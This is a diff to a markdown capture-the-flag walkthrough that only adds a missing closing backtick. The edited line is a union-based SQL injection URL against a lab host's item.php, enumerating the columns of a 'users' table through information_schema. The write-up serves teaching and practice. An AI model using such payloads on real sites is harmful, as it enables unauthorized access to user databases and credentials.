@@ -51,7 +51,7 @@ Further enumeration led me to expose the table names:
 
 And the columns of table 'users':
 
-`http://10.10.169.116/item.php?id=1 union select 1,2,3, group_concat(column_name),5 from information_schema.columns where table_schema = database() and table_name = “users”
+`http://10.10.169.116/item.php?id=1 union select 1,2,3, group_concat(column_name),5 from information_schema.columns where table_schema = database() and table_name = “users”`
 
 ![image](https://github.com/CTF-Walkthroughs/CTF-Walkthroughs-Wiki/assets/97861439/f464dd40-e1db-49b0-a112-995de458d92d)
 
